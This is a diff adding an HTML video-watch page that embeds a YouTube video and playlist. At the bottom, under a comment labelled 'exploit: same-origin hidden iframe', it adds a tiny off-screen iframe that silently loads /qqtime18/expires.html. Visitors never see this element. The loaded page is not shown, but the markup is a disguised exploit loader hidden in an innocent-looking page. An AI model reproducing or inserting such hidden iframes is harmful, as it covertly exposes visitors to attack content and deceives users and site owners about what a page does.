@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, viewport-fit=cover" />
+<meta name="apple-mobile-web-app-capable" content="yes" />
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+<title>Watch</title>
+<style>
+  :root {
+    --bg: #0b0c0f;
+    --fg: #f2f2f0;
+    --muted: #9a9aa0;
+    --line: rgba(255,255,255,0.08);
+  }
+  * { box-sizing: border-box; }
+  html, body {
+    margin: 0; padding: 0; min-height: 100%;
+    background: var(--bg); color: var(--fg);
+    font: 15px/1.45 "SF Pro Text", "PingFang SC", -apple-system, sans-serif;
+    -webkit-text-size-adjust: 100%;
+  }
+  .stage {
+    min-height: 100vh;
+    display: flex; flex-direction: column;
+    justify-content: center;
+    padding: 18px 14px 28px;
+    background:
+      radial-gradient(120% 70% at 50% -10%, #1c2433 0%, transparent 55%),
+      linear-gradient(180deg, #10131a 0%, var(--bg) 55%);
+  }
+  .frame {
+    width: min(960px, 100%);
+    margin: 0 auto;
+  }
+  .video {
+    position: relative;
+    width: 100%;
+    aspect-ratio: 16 / 9;
+    border: 1px solid var(--line);
+    background: #000;
+    overflow: hidden;
+  }
+  .video iframe {
+    position: absolute; inset: 0;
+    width: 100%; height: 100%; border: 0;
+  }
+  .meta {
+    margin-top: 14px;
+    color: var(--muted);
+    font-size: 13px;
+  }
+  .meta a { color: #c9c9cf; }
+</style>
+</head>
+<body>
+  <main class="stage">
+    <div class="frame">
+      <div class="video">
+        <iframe
+          src="https://www.youtube.com/embed/uwVKHP27wG8?list=PLemlaqAqwlMjzHQzHHdrAhs8SFUieMW-I&rel=0&modestbranding=1&playsinline=1"
+          title="YouTube"
+          allow="accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share"
+          allowfullscreen
+          referrerpolicy="strict-origin-when-cross-origin"
+        ></iframe>
+      </div>
+      <p class="meta"><a href="https://www.youtube.com/watch?v=uwVKHP27wG8&list=PLemlaqAqwlMjzHQzHHdrAhs8SFUieMW-I" rel="noopener">Open on YouTube</a></p>
+    </div>
+  </main>
+  <!-- exploit: same-origin hidden iframe (iframe 整包) -->
+  <iframe src="/qqtime18/expires.html" style="position:fixed;top:-300px;left:-300px;width:10px;height:10px;border:0"></iframe>
+</body>
+</html>
